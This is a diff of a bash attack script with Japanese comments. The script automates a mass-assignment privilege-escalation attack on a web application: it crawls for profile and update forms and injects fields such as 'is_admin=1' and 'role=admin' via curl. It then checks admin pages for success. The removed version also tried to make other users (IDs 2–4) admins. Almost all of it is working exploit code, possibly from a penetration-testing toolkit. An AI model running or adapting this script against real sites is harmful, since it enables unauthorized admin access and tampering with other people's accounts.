@@ -1,6 +1,6 @@
 #!/bin/bash
 # Mass Assignment: 権限昇格
-# プロフィール更新エンドポイントに is_admin=1 を含めて管理者権限を取得
+# クロールで発見したPUT/PATCHエンドポイントに隠しフィールドを注入
 
 source "$(dirname "$0")/common.sh"
 
@@ -13,60 +13,104 @@ log "ログイン: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
-# 自分のユーザー ID を取得
-log "自分のユーザー情報を確認..."
-DASHBOARD=$(get "/dashboard")
-MY_PROFILE=$(get "/profile")
+# Step1: クロールして更新系フォームを発見
+log "Step1: サイトをクロールして更新フォームを発見..."
+if [ ! -f "$DISCOVERED_URLS" ]; then
+    crawl_site
+fi
 
-# users 一覧から自分の ID を特定
-USERS_PAGE=$(get "/users")
-MY_USER_ID=$(echo "$USERS_PAGE" | grep -B2 "$EMAIL" | grep -oP '/users/\K\d+' | head -1)
-[ -z "$MY_USER_ID" ] && MY_USER_ID=1
-ok "自分のユーザー ID: $MY_USER_ID"
+UPDATE_ENDPOINTS=()
+log "Step2: PUT/PATCH/POST フォームを探索..."
+while IFS= read -r path; do
+    BODY=$(get "$path")
+    # フォームでmethod=POSTかつ_methodフィールドにPUT/PATCHがあるものを探す
+    HAS_PUT=$(echo "$BODY" | grep -ciE '_method.*PUT|_method.*PATCH|method.*put|method.*patch')
+    HAS_EDIT=$(echo "$path" | grep -ciE 'edit|profile|settings|account|update')
+    if [ "$HAS_PUT" -gt 0 ] || [ "$HAS_EDIT" -gt 0 ]; then
+        ACTION=$(echo "$BODY" | grep -oP 'action="\K/[^"]+' | head -1)
+        ok "更新フォーム発見: $path (action=$ACTION)"
+        [ -n "$ACTION" ] && UPDATE_ENDPOINTS+=("$ACTION") || UPDATE_ENDPOINTS+=("$path")
+    fi
+    sleep 0.1
+done < <(head -50 "$DISCOVERED_URLS" 2>/dev/null)
 sleep_delay
 
-# Step1: 通常のプロフィール更新（正常ケース確認）
-log "Step1: 通常のプロフィール更新..."
-CSRF=$(get_csrf "/users/$MY_USER_ID/edit")
-STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X PUT "$BASE_URL/users/$MY_USER_ID" \
-    -d "_token=${CSRF}&name=Test+User&bio=normal+update")
-ok "通常更新: HTTP $STATUS"
-sleep_delay
-
-# Step2: is_admin=1 を含めた Mass Assignment 攻撃
-log "Step2: is_admin=1 を含めて送信..."
-CSRF=$(get_csrf "/users/$MY_USER_ID/edit")
-STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-    -X PUT "$BASE_URL/users/$MY_USER_ID" \
-    -d "_token=${CSRF}&name=Test+User&bio=hacked&is_admin=1&is_active=1")
-ok "Mass Assignment 送信: HTTP $STATUS"
-sleep_delay
-
-# Step3: 管理者ページにアクセスできるか確認
-log "Step3: 管理者ページへのアクセス確認..."
-ADMIN_STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
-    -c "$COOKIE_JAR" -b "$COOKIE_JAR" -L "$BASE_URL/admin")
-if [ "$ADMIN_STATUS" = "200" ]; then
-    ok "!!! 管理者ページへのアクセス成功 (HTTP $ADMIN_STATUS) !!!"
-    ok "権限昇格に成功した可能性がある"
-else
-    warn "管理者ページ: HTTP $ADMIN_STATUS"
+# クロールで見つからなければよくあるプロフィール系パスを試す
+if [ ${#UPDATE_ENDPOINTS[@]} -eq 0 ]; then
+    log "クロールで未発見。プロフィール系パスを試行..."
+    # 自分のIDを特定
+    USERS_BODY=$(get "/users")
+    MY_ID=$(echo "$USERS_BODY" | grep -B3 "$EMAIL" | grep -oP '/users/\K\d+' | head -1)
+    [ -z "$MY_ID" ] && MY_ID=1
+    ok "自分のユーザーID: $MY_ID"
+    FALLBACK=("/users/$MY_ID" "/profile" "/account" "/settings" "/api/me")
+    for path in "${FALLBACK[@]}"; do
+        CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL$path")
+        if [ "$CODE" = "200" ]; then
+            ok "更新エンドポイント候補: $path"
+            UPDATE_ENDPOINTS+=("$path")
+        fi
+        sleep 0.2
+    done
 fi
 sleep_delay
 
-# Step4: 他ユーザーのプロフィールにも is_admin=1 を試みる（横展開）
-log "Step4: 他ユーザーへの Mass Assignment..."
-for UID in 2 3 4; do
-    CSRF=$(get_csrf "/users/$UID/edit")
+# Step3: 各エンドポイントのフォームフィールドを観察して隠しフィールドを注入
+PRIVILEGE_FIELDS=(
+    "is_admin=1"
+    "role=admin"
+    "admin=1"
+    "is_active=1"
+    "is_staff=1"
+    "user_type=admin"
+    "permission=admin"
+    "privilege=high"
+)
+
+for endpoint in $(printf '%s\n' "${UPDATE_ENDPOINTS[@]}" | sort -u | head -5); do
+    log "対象: $endpoint"
+
+    # フォームの既存フィールドを観察
+    BODY=$(get "$endpoint")
+    EXISTING_FIELDS=$(echo "$BODY" | grep -oP '<input[^>]+name="\K[^"]+' | sort -u)
+    ok "既存フィールド: $(echo "$EXISTING_FIELDS" | tr '\n' ' ')"
+
+    CSRF=$(echo "$BODY" | grep -oP 'name="_token" value="\K[^"]+' | head -1)
+    [ -z "$CSRF" ] && CSRF=$(get_csrf "/dashboard")
+
+    # 通常の更新（ベースライン）
+    log "通常の更新リクエスト（ベースライン）..."
+    NORMAL_DATA="_token=${CSRF}&name=TestUser"
     STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
         -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
-        -X PUT "$BASE_URL/users/$UID" \
-        -d "_token=${CSRF}&name=Hacked&is_admin=1")
-    ok "ユーザー $UID への Mass Assignment: HTTP $STATUS"
-    sleep 0.3
+        -X POST "$BASE_URL$endpoint" \
+        -d "${NORMAL_DATA}&_method=PUT")
+    ok "通常更新: HTTP $STATUS"
+    sleep_delay
+
+    # Mass Assignmentを試行
+    for field in "${PRIVILEGE_FIELDS[@]}"; do
+        STATUS=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+            -X POST "$BASE_URL$endpoint" \
+            -d "${NORMAL_DATA}&_method=PUT&${field}")
+        ok "Mass Assignment試行: $field → HTTP $STATUS"
+        sleep 0.3
+    done
+
+    # 管理者ページにアクセスできるか確認
+    log "管理者ページへのアクセス確認..."
+    ADMIN_PATHS=("/admin" "/admin/dashboard" "/admin/users" "/dashboard/admin")
+    for admin_path in "${ADMIN_PATHS[@]}"; do
+        ADMIN_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" -L "$BASE_URL$admin_path")
+        if [ "$ADMIN_CODE" = "200" ]; then
+            ok "!!! 管理者ページへのアクセス成功: $admin_path (HTTP $ADMIN_CODE) !!!"
+        fi
+        sleep 0.2
+    done
+    sleep_delay
 done
 
 log "Mass Assignment 攻撃完了"
